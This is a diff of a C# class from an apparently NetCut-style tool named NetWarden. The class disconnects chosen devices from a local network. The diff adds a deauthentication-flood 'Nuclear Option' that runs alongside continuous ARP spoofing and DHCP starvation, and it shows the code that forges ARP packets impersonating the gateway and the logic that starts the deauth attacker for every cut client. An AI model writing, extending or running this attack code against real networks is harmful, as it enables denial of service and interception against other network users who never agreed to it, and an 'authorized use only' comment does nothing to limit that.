@@ -5,24 +5,53 @@ using SharpPcap.LibPcap;
 namespace NetWarden.Core.Services;
 
 /// <summary>
-/// Performs the "cutting" of devices. Implements the Hybrid Approach:
+/// Performs the "cutting" of devices. Implements the full Hybrid Approach:
 ///
-///   * Strategy 1 (always on): continuous ARP flooding/spoofing of each
-///     targeted client, which is effective on wired/Ethernet links.
-///   * Strategy 2 (WiFi only): when the active link is detected as WiFi, a
-///     <see cref="DhcpStarver"/> is engaged in parallel because ARP spoofing
-///     alone is unreliable over 802.11.
+///   Strategy 1 (always on)
+///   ----------------------
+///   Continuous ARP flooding/spoofing of each targeted client. Effective on
+///   wired/Ethernet links and kept running on every link type.
 ///
-/// The DHCP starvation runs while at least one client is cut and the link is
-/// WiFi; it is stopped automatically once all clients are restored.
+///   Strategy 2 (WiFi only)
+///   ----------------------
+///   DHCP starvation via <see cref="DhcpStarver"/>. Engaged automatically when
+///   the active link is WiFi, because ARP spoofing alone is unreliable over
+///   802.11. Stops when all clients are restored.
+///
+///   Strategy 3 — Nuclear Option (WiFi only, requires monitor mode)
+///   ---------------------------------------------------------------
+///   Deauthentication attack via <see cref="DeauthAttacker"/>. Sends spoofed
+///   IEEE 802.11 Deauthentication frames (AP→client AND client→AP) to forcibly
+///   disconnect the target from the access point at the 802.11 layer. This is
+///   the most aggressive strategy and is engaged on WiFi alongside DHCP
+///   starvation when at least one client is cut.
+///
+///   If the adapter does not support monitor mode (e.g. many Windows adapters),
+///   <see cref="DeauthAttacker"/> gracefully degrades and only Strategies 1+2
+///   remain active. The GUI indicator reflects this.
+///
+/// AUTHORIZED USE ONLY — use only on networks you own or are permitted to test.
 /// </summary>
 internal class Killer : IDisposable
 {
-    private Scanner _scanner;
-    private DeviceManager _deviceManager;
-    private LibPcapLiveDevice _device;
-    private CancellationTokenSource _cancellationTokenSource;
-    private DhcpStarver _dhcpStarver;
+    private readonly Scanner _scanner;
+    private readonly DeviceManager _deviceManager;
+    private readonly LibPcapLiveDevice _device;
+    private readonly CancellationTokenSource _cancellationTokenSource;
+    private readonly DhcpStarver _dhcpStarver;
+    private readonly DeauthAttacker _deauthAttacker;
+
+    /// <summary>
+    /// True when the Nuclear Option (deauth) is enabled by the user.
+    /// When false, only Strategies 1 and 2 run (ARP + DHCP starvation).
+    /// </summary>
+    public bool NuclearOptionEnabled { get; private set; } = false;
+
+    /// <summary>
+    /// Whether the adapter supports monitor mode (required for deauth).
+    /// Populated after the first attempt to start the deauth attacker.
+    /// </summary>
+    public bool IsMonitorModeSupported => _deauthAttacker.IsMonitorModeSupported;
 
     public Killer(Scanner scanner, DeviceManager deviceManager)
     {
@@ -30,6 +59,7 @@ internal class Killer : IDisposable
         _deviceManager = deviceManager;
         _device = _deviceManager.CreateDevice();
         _dhcpStarver = new DhcpStarver(deviceManager);
+        _deauthAttacker = new DeauthAttacker(deviceManager);
         _cancellationTokenSource = new CancellationTokenSource();
 
         // Classify the active adapter once at startup so the hybrid logic and
@@ -38,6 +68,10 @@ internal class Killer : IDisposable
 
         StartKillerJob();
     }
+
+    // -------------------------------------------------------------------------
+    // Public cut / restore API
+    // -------------------------------------------------------------------------
 
     public void Kill(Client victim)
     {
@@ -62,44 +96,86 @@ internal class Killer : IDisposable
     {
         foreach (var client in _scanner.GetClients())
         {
-            if (client.Value.IsKilled)
-            {
-                client.Value.IsKilled = false;
-            }
+            client.Value.IsKilled = false;
         }
 
         UpdateHybridMode();
     }
 
+    // -------------------------------------------------------------------------
+    // Nuclear Option toggle
+    // -------------------------------------------------------------------------
+
     /// <summary>
-    /// Enables or disables the DHCP-starvation fallback based on the current
-    /// link type and whether any clients are presently cut.
+    /// Enables the Nuclear Option (deauthentication attack) for all currently
+    /// cut clients. Has no effect on wired links.
+    /// </summary>
+    public void EnableNuclearOption()
+    {
+        NuclearOptionEnabled = true;
+        UpdateHybridMode();
+    }
+
+    /// <summary>
+    /// Disables the Nuclear Option. Deauth flooding stops immediately; ARP and
+    /// DHCP starvation continue as before.
+    /// </summary>
+    public void DisableNuclearOption()
+    {
+        NuclearOptionEnabled = false;
+        _deauthAttacker.Stop();
+    }
+
+    // -------------------------------------------------------------------------
+    // Hybrid mode orchestration
+    // -------------------------------------------------------------------------
+
+    /// <summary>
+    /// Evaluates the current state (link type, cut clients, nuclear flag) and
+    /// starts/stops Strategies 2 and 3 accordingly.
+    /// Strategy 1 (ARP) always runs in <see cref="StartKillerJob"/>.
     /// </summary>
     private void UpdateHybridMode()
     {
         try
         {
             bool anyKilled = _scanner.GetClients().Values.Any(c => c.IsKilled);
+            bool isWifi = NetworkTypeDetector.ShouldUseDhcpStarvation; // true on WiFi
 
-            if (NetworkTypeDetector.ShouldUseDhcpStarvation && anyKilled)
-            {
+            // Strategy 2: DHCP starvation
+            if (isWifi && anyKilled)
                 _dhcpStarver.Start();
+            else
+                _dhcpStarver.Stop();
+
+            // Strategy 3: Nuclear Option (deauth)
+            if (isWifi && anyKilled && NuclearOptionEnabled)
+            {
+                var killedClients = _scanner.GetClients().Values
+                    .Where(c => c.IsKilled)
+                    .Select(c => c.Mac)
+                    .ToList();
+                _deauthAttacker.StartForClients(killedClients, HostInfo.GatewayMac);
             }
             else
             {
-                _dhcpStarver.Stop();
+                _deauthAttacker.Stop();
             }
         }
-        catch { }
+        catch { /* best-effort */ }
     }
+
+    // -------------------------------------------------------------------------
+    // Strategy 1: ARP spoofing loop (always on)
+    // -------------------------------------------------------------------------
 
     private void SpoofTarget(Client client)
     {
         var arpPacket = new ArpPacket(ArpOperation.Request,
-                    targetHardwareAddress: client.Mac,
-                    targetProtocolAddress: client.Ip,
-                    senderHardwareAddress: HostInfo.HostMac,
-                    senderProtocolAddress: HostInfo.GatewayIp);
+            targetHardwareAddress: client.Mac,
+            targetProtocolAddress: client.Ip,
+            senderHardwareAddress: HostInfo.HostMac,
+            senderProtocolAddress: HostInfo.GatewayIp);
 
         var etherPacket = new EthernetPacket(
             sourceHardwareAddress: HostInfo.HostMac,
@@ -122,9 +198,7 @@ internal class Killer : IDisposable
                     foreach (var client in _scanner.GetClients())
                     {
                         if (client.Value.IsKilled)
-                        {
                             SpoofTarget(client.Value);
-                        }
                     }
                 }
                 catch { }
@@ -133,11 +207,14 @@ internal class Killer : IDisposable
         });
     }
 
+    // -------------------------------------------------------------------------
+
     public void Dispose()
     {
         GC.SuppressFinalize(this);
 
         UnKillAll();
+        _deauthAttacker.Dispose();
         _dhcpStarver.Dispose();
         _cancellationTokenSource.Cancel();
         _device.Dispose();
